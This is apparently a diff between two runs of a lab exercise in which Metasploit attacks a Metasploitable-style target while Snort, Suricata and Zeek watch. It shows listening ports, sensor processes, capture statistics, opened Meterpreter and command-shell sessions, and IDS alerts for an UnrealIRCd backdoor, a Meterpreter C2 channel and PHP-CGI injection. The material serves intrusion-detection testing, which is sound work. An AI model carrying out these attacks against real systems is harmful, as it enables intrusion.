@@ -1,8 +1,8 @@
 ### firewall state on the target before the attacks
-LISTEN     0      128                      :::22                      :::*     
 LISTEN     0      128                      :::631                     :::*     
 LISTEN     0      50                       :::445                     :::*     
 LISTEN     0      50                       :::139                     :::*     
+LISTEN     0      128                      :::44303                   :::*     
 LISTEN     0      128                      :::111                     :::*     
 LISTEN     0      50                       :::8080                    :::*     
 LISTEN     0      128                      :::80                      :::*     
@@ -24,24 +24,25 @@ ls: cannot access '/usr/sbin/suricata': No such file or directory
 /usr/sbin/snort
 /usr/bin/suricata
 --- processes
-   7617 snort           snort -c /etc/snort/snort.conf -i enp0s8 -A fast -q -l /tmp/ids
-   7618 Suricata-Main   suricata -c /etc/suricata/suricata.yaml -i enp0s8 -l /tmp/ids
-   7619 zeek            /opt/zeek/bin/zeek -i enp0s8 local
+   8682 snort           snort -c /etc/snort/snort.conf -i enp0s8 -A fast -q -l /tmp/ids
+   8683 Suricata-Main   suricata -c /etc/suricata/suricata.yaml -i enp0s8 -l /tmp/ids
+   8684 zeek            /opt/zeek/bin/zeek -i enp0s8 local
 --- files in /tmp/ids
-total 52
--rw-r--r-- 1 root root     0 Dec 26 20:04 alert
--rw-r--r-- 1 root root     0 Dec 26 20:04 eve.json
--rw-r--r-- 1 root root     0 Dec 26 20:04 fast.log
--rw-r--r-- 1 root root 35796 Dec 26 20:04 loaded_scripts.log
--rw-r--r-- 1 root root   251 Dec 26 20:04 packet_filter.log
--rw-r--r-- 1 root root     0 Dec 26 20:04 snort-run.log
--rw------- 1 root root     0 Dec 26 20:04 snort.log.1798315483
--rw-r--r-- 1 root root   708 Dec 26 20:04 stats.log
--rw-r--r-- 1 root root  2837 Dec 26 20:04 suricata-run.log
--rw-r--r-- 1 root root    21 Dec 26 20:04 zeek-run.log
+total 56
+-rw-r--r-- 1 root root     0 Dec 26 21:10 alert
+-rw-r--r-- 1 root root   772 Dec 26 21:10 dns.log
+-rw-r--r-- 1 root root     0 Dec 26 21:10 eve.json
+-rw-r--r-- 1 root root     0 Dec 26 21:10 fast.log
+-rw-r--r-- 1 root root 35796 Dec 26 21:10 loaded_scripts.log
+-rw-r--r-- 1 root root   251 Dec 26 21:10 packet_filter.log
+-rw-r--r-- 1 root root     0 Dec 26 21:10 snort-run.log
+-rw------- 1 root root     0 Dec 26 21:10 snort.log.1798319417
+-rw-r--r-- 1 root root   708 Dec 26 21:10 stats.log
+-rw-r--r-- 1 root root  2837 Dec 26 21:10 suricata-run.log
+-rw-r--r-- 1 root root    21 Dec 26 21:10 zeek-run.log
 --- memory
                total        used        free      shared  buff/cache   available
-Mem:            3915         717        2381           1        1056        3198
+Mem:            3915         703        2428           1        1020        3212
 --- snort log:
 --- suricata log:
 Notice: suricata: This is Suricata version 7.0.3 RELEASE running in SYSTEM mode
@@ -60,17 +61,16 @@ Info: detect: 33 signatures processed. 0 are IP-only rules, 14 are inspecting pa
 listening on enp0s8
 
 --- kernel messages
-[  320.538960] e1000 0000:00:03.0 enp0s3: left promiscuous mode
-[  322.266965] e1000 0000:00:08.0 enp0s8: left promiscuous mode
-[  356.955674] e1000 0000:00:08.0 enp0s8: entered promiscuous mode
-[  541.658672] workqueue: drm_fb_helper_damage_work hogged CPU for >10000us 4 times, consider switching to WQ_UNBOUND
+[  411.183962] e1000 0000:00:03.0 enp0s3: left promiscuous mode
+[  412.276829] e1000 0000:00:08.0 enp0s8: left promiscuous mode
+[  457.372017] e1000 0000:00:08.0 enp0s8: entered promiscuous mode
+[  479.083894] workqueue: drm_fb_helper_damage_work hogged CPU for >10000us 4 times, consider switching to WQ_UNBOUND
 ### capture started on the sensor
 capture started on enp0s8 -> /tmp/part2-sensor.pcap
-7729 tcpdump -i enp0s8 -w /tmp/part2-sensor.pcap -U -s 0 -n
+8791 tcpdump -i enp0s8 -w /tmp/part2-sensor.pcap -U -s 0 -n
 ### msfconsole
 [rsh kali try 1 rc=255: [sudo] password for kali: ]
 [sudo] password for kali: 
-
 Active sessions
 ===============
 
@@ -127,8 +127,9 @@ No active sessions.
 resource (/tmp/p2/drb.rc)> exit -y
 
 === all sessions across the consoles ===
-[*] Meterpreter session 1 opened (192.168.56.10:4446 -> 192.168.56.20:44753) at 2026-12-26 15:09:42 -0500
-[*] SSH session 1 opened (192.168.56.10:36193 -> 192.168.56.20:22) at 2026-12-26 15:08:51 -0500
+[*] Meterpreter session 1 opened (192.168.56.10:4446 -> 192.168.56.20:44607) at 2026-12-26 16:16:18 -0500
+[*] Command shell session 1 opened (192.168.56.10:4449 -> 192.168.56.20:45648) at 2026-12-26 16:18:23 -0500
+[*] SSH session 1 opened (192.168.56.10:42231 -> 192.168.56.20:22) at 2026-12-26 16:15:16 -0500
 === END PART 2 ===
 ### the writable samba share into the web root
 [sudo] password for kali: === 2.webroot start ===
@@ -177,102 +178,102 @@ tree connect failed: NT_STATUS_ACCESS_DENIED
 === END 2.webroot ===
 ### stop the capture
 capture stopped
--rw-r--r-- 1 tcpdump tcpdump 1738807 Dec 26 20:17 /tmp/part2-sensor.pcap
+-rw-r--r-- 1 tcpdump tcpdump 9792513 Dec 26 21:26 /tmp/part2-sensor.pcap
 File name:           /tmp/part2-sensor.pcap
 File type:           Wireshark/tcpdump/... - pcap
 File encapsulation:  Ethernet
 File timestamp precision:  microseconds (6)
 Packet size limit:   file hdr: 262144 bytes
-Number of packets:   1824
-File size:           1738 kB
-Data size:           1709 kB
-Capture duration:    718.054670 seconds
-First packet time:   2026-12-26 20:05:41.264333
-Last packet time:    2026-12-26 20:17:39.319003
-Data byte rate:      2380 bytes/s
+Number of packets:   56 k
+File size:           9792 kB
+Data size:           8880 kB
+Capture duration:    851.683534 seconds
+First packet time:   2026-12-26 21:11:51.629619
+Last packet time:    2026-12-26 21:26:03.313153
+Data byte rate:      10 kBps
 ### stop engines
 --- snort alerts: 40 lines
-12/26-20:05:41.264333  [**] [1:2000003:1] MS3LAB FTP control connection to the target [**] [Priority: 0] {TCP} 192.168.56.10:36555 -> 192.168.56.20:21
-12/26-20:05:41.324675  [**] [1:2000003:1] MS3LAB FTP control connection to the target [**] [Priority: 0] {TCP} 192.168.56.10:45669 -> 192.168.56.20:21
-12/26-20:06:33.301942  [**] [1:2000026:1] MS3LAB UnrealIRCd service connection on 6697 [**] [Priority: 0] {TCP} 192.168.56.10:44215 -> 192.168.56.20:6697
-12/26-20:06:34.903092  [**] [1:2000026:1] MS3LAB UnrealIRCd service connection on 6697 [**] [Priority: 0] {TCP} 192.168.56.10:38833 -> 192.168.56.20:6697
-12/26-20:06:34.906894  [**] [1:2000027:1] MS3LAB UnrealIRCd backdoor command prefix seen [**] [Priority: 0] {TCP} 192.168.56.10:38833 -> 192.168.56.20:6697
-12/26-20:07:36.984200  [**] [1:2000026:1] MS3LAB UnrealIRCd service connection on 6697 [**] [Priority: 0] {TCP} 192.168.56.10:35859 -> 192.168.56.20:6697
-12/26-20:07:47.026338  [**] [1:2000026:1] MS3LAB UnrealIRCd service connection on 6697 [**] [Priority: 0] {TCP} 192.168.56.10:46605 -> 192.168.56.20:6697
-12/26-20:07:47.028310  [**] [1:2000027:1] MS3LAB UnrealIRCd backdoor command prefix seen [**] [Priority: 0] {TCP} 192.168.56.10:46605 -> 192.168.56.20:6697
-12/26-20:08:50.759317  [**] [1:2000002:1] MS3LAB SSH connection to the target [**] [Priority: 0] {TCP} 192.168.56.10:36193 -> 192.168.56.20:22
-12/26-20:09:06.299922  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Priority: 0] {TCP} 192.168.56.10:39173 -> 192.168.56.20:445
-12/26-20:09:06.471354  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Priority: 0] {TCP} 192.168.56.10:36505 -> 192.168.56.20:445
-12/26-20:09:06.508396  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Priority: 0] {TCP} 192.168.56.10:41981 -> 192.168.56.20:445
-12/26-20:09:06.568356  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Priority: 0] {TCP} 192.168.56.10:33389 -> 192.168.56.20:445
-12/26-20:09:06.619871  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Priority: 0] {TCP} 192.168.56.10:46053 -> 192.168.56.20:445
-12/26-20:09:41.982982  [**] [1:2000005:1] MS3LAB connection to the Tomcat connector on 8080 [**] [Priority: 0] {TCP} 192.168.56.10:35971 -> 192.168.56.20:8080
-12/26-20:09:42.196830  [**] [1:2000022:1] MS3LAB meterpreter C2 channel on 4446 [**] [Priority: 0] {TCP} 192.168.56.20:44753 -> 192.168.56.10:4446
-12/26-20:10:37.960543  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:38353 -> 192.168.56.20:80
-12/26-20:10:38.068931  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:44145 -> 192.168.56.20:80
-12/26-20:10:38.085162  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:42411 -> 192.168.56.20:80
-12/26-20:10:38.228976  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:39749 -> 192.168.56.20:80
-12/26-20:10:38.424690  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:36247 -> 192.168.56.20:80
-12/26-20:10:38.553517  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:44239 -> 192.168.56.20:80
-12/26-20:10:43.651002  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:35717 -> 192.168.56.20:80
-12/26-20:10:43.772275  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:38811 -> 192.168.56.20:80
-12/26-20:11:26.027591  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:37779 -> 192.168.56.20:80
-12/26-20:11:31.046467  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:41003 -> 192.168.56.20:80
-12/26-20:15:56.318377  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:37175 -> 192.168.56.20:80
-12/26-20:15:56.417053  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:45509 -> 192.168.56.20:80
-12/26-20:15:56.456686  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:39967 -> 192.168.56.20:80
-12/26-20:15:56.496886  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:33181 -> 192.168.56.20:80
-12/26-20:15:56.577480  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:33839 -> 192.168.56.20:80
-12/26-20:16:31.871261  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:42143 -> 192.168.56.20:80
-12/26-20:16:31.872301  [**] [1:2000016:1] MS3LAB PHP-CGI argument injection attempt [**] [Priority: 0] {TCP} 192.168.56.10:42143 -> 192.168.56.20:80
-12/26-20:17:39.022795  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Priority: 0] {TCP} 192.168.56.10:54280 -> 192.168.56.20:445
-12/26-20:17:39.060280  [**] [1:2000008:1] MS3LAB NetBIOS session connection to the target [**] [Priority: 0] {TCP} 192.168.56.10:53832 -> 192.168.56.20:139
-12/26-20:17:39.136776  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Priority: 0] {TCP} 192.168.56.10:54296 -> 192.168.56.20:445
-12/26-20:17:39.189637  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:47038 -> 192.168.56.20:80
-12/26-20:17:39.210459  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:47052 -> 192.168.56.20:80
-12/26-20:17:39.230127  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:47062 -> 192.168.56.20:80
-12/26-20:17:39.281859  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Priority: 0] {TCP} 192.168.56.10:54302 -> 192.168.56.20:445
+12/26-21:11:51.629619  [**] [1:2000003:1] MS3LAB FTP control connection to the target [**] [Priority: 0] {TCP} 192.168.56.10:39707 -> 192.168.56.20:21
+12/26-21:11:51.720358  [**] [1:2000003:1] MS3LAB FTP control connection to the target [**] [Priority: 0] {TCP} 192.168.56.10:42167 -> 192.168.56.20:21
+12/26-21:12:50.147616  [**] [1:2000026:1] MS3LAB UnrealIRCd service connection on 6697 [**] [Priority: 0] {TCP} 192.168.56.10:38577 -> 192.168.56.20:6697
+12/26-21:13:03.661803  [**] [1:2000026:1] MS3LAB UnrealIRCd service connection on 6697 [**] [Priority: 0] {TCP} 192.168.56.10:42991 -> 192.168.56.20:6697
+12/26-21:13:03.667191  [**] [1:2000027:1] MS3LAB UnrealIRCd backdoor command prefix seen [**] [Priority: 0] {TCP} 192.168.56.10:42991 -> 192.168.56.20:6697
+12/26-21:14:08.072346  [**] [1:2000026:1] MS3LAB UnrealIRCd service connection on 6697 [**] [Priority: 0] {TCP} 192.168.56.10:36229 -> 192.168.56.20:6697
+12/26-21:14:08.118563  [**] [1:2000026:1] MS3LAB UnrealIRCd service connection on 6697 [**] [Priority: 0] {TCP} 192.168.56.10:41201 -> 192.168.56.20:6697
+12/26-21:14:08.126518  [**] [1:2000027:1] MS3LAB UnrealIRCd backdoor command prefix seen [**] [Priority: 0] {TCP} 192.168.56.10:41201 -> 192.168.56.20:6697
+12/26-21:15:15.140001  [**] [1:2000002:1] MS3LAB SSH connection to the target [**] [Priority: 0] {TCP} 192.168.56.10:42231 -> 192.168.56.20:22
+12/26-21:15:35.895752  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Priority: 0] {TCP} 192.168.56.10:39087 -> 192.168.56.20:445
+12/26-21:15:36.184804  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Priority: 0] {TCP} 192.168.56.10:39015 -> 192.168.56.20:445
+12/26-21:15:36.241231  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Priority: 0] {TCP} 192.168.56.10:37855 -> 192.168.56.20:445
+12/26-21:15:36.392219  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Priority: 0] {TCP} 192.168.56.10:32949 -> 192.168.56.20:445
+12/26-21:15:36.460372  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Priority: 0] {TCP} 192.168.56.10:45131 -> 192.168.56.20:445
+12/26-21:16:17.174557  [**] [1:2000005:1] MS3LAB connection to the Tomcat connector on 8080 [**] [Priority: 0] {TCP} 192.168.56.10:42263 -> 192.168.56.20:8080
+12/26-21:16:17.892235  [**] [1:2000022:1] MS3LAB meterpreter C2 channel on 4446 [**] [Priority: 0] {TCP} 192.168.56.20:44607 -> 192.168.56.10:4446
+12/26-21:17:17.615966  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:41809 -> 192.168.56.20:80
+12/26-21:17:18.009928  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:42589 -> 192.168.56.20:80
+12/26-21:17:18.036516  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:39789 -> 192.168.56.20:80
+12/26-21:17:18.422019  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:36863 -> 192.168.56.20:80
+12/26-21:17:18.838750  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:45171 -> 192.168.56.20:80
+12/26-21:17:19.196421  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:34849 -> 192.168.56.20:80
+12/26-21:17:24.532880  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:40291 -> 192.168.56.20:80
+12/26-21:17:24.943418  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:35391 -> 192.168.56.20:80
+12/26-21:18:11.808469  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:44169 -> 192.168.56.20:80
+12/26-21:18:16.833161  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:34521 -> 192.168.56.20:80
+12/26-21:24:12.317561  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:44645 -> 192.168.56.20:80
+12/26-21:24:12.536845  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:44365 -> 192.168.56.20:80
+12/26-21:24:12.631306  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:43067 -> 192.168.56.20:80
+12/26-21:24:12.742553  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:33577 -> 192.168.56.20:80
+12/26-21:24:12.898552  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:41769 -> 192.168.56.20:80
+12/26-21:24:52.659645  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:41747 -> 192.168.56.20:80
+12/26-21:24:52.659645  [**] [1:2000016:1] MS3LAB PHP-CGI argument injection attempt [**] [Priority: 0] {TCP} 192.168.56.10:41747 -> 192.168.56.20:80
+12/26-21:26:02.870089  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Priority: 0] {TCP} 192.168.56.10:56698 -> 192.168.56.20:445
+12/26-21:26:02.938592  [**] [1:2000008:1] MS3LAB NetBIOS session connection to the target [**] [Priority: 0] {TCP} 192.168.56.10:57930 -> 192.168.56.20:139
+12/26-21:26:03.069673  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Priority: 0] {TCP} 192.168.56.10:56714 -> 192.168.56.20:445
+12/26-21:26:03.139137  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:50032 -> 192.168.56.20:80
+12/26-21:26:03.167630  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:50044 -> 192.168.56.20:80
+12/26-21:26:03.198123  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Priority: 0] {TCP} 192.168.56.10:50058 -> 192.168.56.20:80
+12/26-21:26:03.272215  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Priority: 0] {TCP} 192.168.56.10:56730 -> 192.168.56.20:445
 --- suricata fast.log: 42 lines
-12/26/2026-20:06:33.301942  [**] [1:2000026:1] MS3LAB UnrealIRCd service connection on 6697 [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:44215 -> 192.168.56.20:6697
-12/26/2026-20:06:34.903092  [**] [1:2000026:1] MS3LAB UnrealIRCd service connection on 6697 [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:38833 -> 192.168.56.20:6697
-12/26/2026-20:06:34.906894  [**] [1:2000027:1] MS3LAB UnrealIRCd backdoor command prefix seen [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:38833 -> 192.168.56.20:6697
-12/26/2026-20:06:34.906894  [**] [1:2000027:1] MS3LAB UnrealIRCd backdoor command prefix seen [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:38833 -> 192.168.56.20:6697
-12/26/2026-20:07:36.984200  [**] [1:2000026:1] MS3LAB UnrealIRCd service connection on 6697 [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:35859 -> 192.168.56.20:6697
-12/26/2026-20:07:47.026338  [**] [1:2000026:1] MS3LAB UnrealIRCd service connection on 6697 [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:46605 -> 192.168.56.20:6697
-12/26/2026-20:07:47.028310  [**] [1:2000027:1] MS3LAB UnrealIRCd backdoor command prefix seen [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:46605 -> 192.168.56.20:6697
-12/26/2026-20:07:47.028653  [**] [1:2000027:1] MS3LAB UnrealIRCd backdoor command prefix seen [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:46605 -> 192.168.56.20:6697
-12/26/2026-20:08:50.759317  [**] [1:2000002:1] MS3LAB SSH connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:36193 -> 192.168.56.20:22
-12/26/2026-20:09:06.299922  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:39173 -> 192.168.56.20:445
-12/26/2026-20:09:06.471354  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:36505 -> 192.168.56.20:445
-12/26/2026-20:09:06.508396  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:41981 -> 192.168.56.20:445
-12/26/2026-20:09:06.568356  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:33389 -> 192.168.56.20:445
-12/26/2026-20:09:06.619871  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:46053 -> 192.168.56.20:445
-12/26/2026-20:09:41.982982  [**] [1:2000005:1] MS3LAB connection to the Tomcat connector on 8080 [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:35971 -> 192.168.56.20:8080
-12/26/2026-20:09:42.196830  [**] [1:2000022:1] MS3LAB meterpreter C2 channel on 4446 [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.20:44753 -> 192.168.56.10:4446
-12/26/2026-20:10:37.960543  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:38353 -> 192.168.56.20:80
-12/26/2026-20:10:38.068931  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:44145 -> 192.168.56.20:80
-12/26/2026-20:10:38.085162  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:42411 -> 192.168.56.20:80
-12/26/2026-20:10:38.228976  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:39749 -> 192.168.56.20:80
-12/26/2026-20:10:38.424690  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:36247 -> 192.168.56.20:80
-12/26/2026-20:10:38.553517  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:44239 -> 192.168.56.20:80
-12/26/2026-20:10:43.651002  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:35717 -> 192.168.56.20:80
-12/26/2026-20:10:43.772275  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:38811 -> 192.168.56.20:80
-12/26/2026-20:11:26.027591  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:37779 -> 192.168.56.20:80
-12/26/2026-20:11:31.046467  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:41003 -> 192.168.56.20:80
-12/26/2026-20:15:56.318377  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:37175 -> 192.168.56.20:80
-12/26/2026-20:15:56.417053  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:45509 -> 192.168.56.20:80
-12/26/2026-20:15:56.456686  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:39967 -> 192.168.56.20:80
-12/26/2026-20:15:56.496886  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:33181 -> 192.168.56.20:80
-12/26/2026-20:15:56.577480  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:33839 -> 192.168.56.20:80
-12/26/2026-20:16:31.871261  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:42143 -> 192.168.56.20:80
-12/26/2026-20:16:31.875993  [**] [1:2000016:1] MS3LAB PHP-CGI argument injection attempt [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:42143 -> 192.168.56.20:80
-12/26/2026-20:17:39.022795  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:54280 -> 192.168.56.20:445
-12/26/2026-20:17:39.060280  [**] [1:2000008:1] MS3LAB NetBIOS session connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:53832 -> 192.168.56.20:139
-12/26/2026-20:17:39.136776  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:54296 -> 192.168.56.20:445
-12/26/2026-20:17:39.189637  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:47038 -> 192.168.56.20:80
-12/26/2026-20:17:39.210459  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:47052 -> 192.168.56.20:80
-12/26/2026-20:17:39.230127  [**] [1:2000004:1] MS3LAB HTTP connection to the target web server [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:47062 -> 192.168.56.20:80
-12/26/2026-20:17:39.281859  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:54302 -> 192.168.56.20:445
+12/26/2026-21:12:50.147616  [**] [1:2000026:1] MS3LAB UnrealIRCd service connection on 6697 [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:38577 -> 192.168.56.20:6697
+12/26/2026-21:13:03.661803  [**] [1:2000026:1] MS3LAB UnrealIRCd service connection on 6697 [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:42991 -> 192.168.56.20:6697
+12/26/2026-21:13:03.667191  [**] [1:2000027:1] MS3LAB UnrealIRCd backdoor command prefix seen [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:42991 -> 192.168.56.20:6697
+12/26/2026-21:13:03.669953  [**] [1:2000027:1] MS3LAB UnrealIRCd backdoor command prefix seen [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:42991 -> 192.168.56.20:6697
+12/26/2026-21:14:08.072346  [**] [1:2000026:1] MS3LAB UnrealIRCd service connection on 6697 [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:36229 -> 192.168.56.20:6697
+12/26/2026-21:14:08.118563  [**] [1:2000026:1] MS3LAB UnrealIRCd service connection on 6697 [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:41201 -> 192.168.56.20:6697
+12/26/2026-21:14:08.126518  [**] [1:2000027:1] MS3LAB UnrealIRCd backdoor command prefix seen [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:41201 -> 192.168.56.20:6697
+12/26/2026-21:14:08.126518  [**] [1:2000027:1] MS3LAB UnrealIRCd backdoor command prefix seen [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:41201 -> 192.168.56.20:6697
+12/26/2026-21:15:15.140001  [**] [1:2000002:1] MS3LAB SSH connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:42231 -> 192.168.56.20:22
+12/26/2026-21:15:35.895752  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:39087 -> 192.168.56.20:445
+12/26/2026-21:15:36.184804  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:39015 -> 192.168.56.20:445
+12/26/2026-21:15:36.241231  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:37855 -> 192.168.56.20:445
+12/26/2026-21:15:36.392219  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:32949 -> 192.168.56.20:445
+12/26/2026-21:15:36.460372  [**] [1:2000009:1] MS3LAB SMB connection to the target [**] [Classification: (null)] [Priority: 3] {TCP} 192.168.56.10:45131 -> 192.168.56.20:445
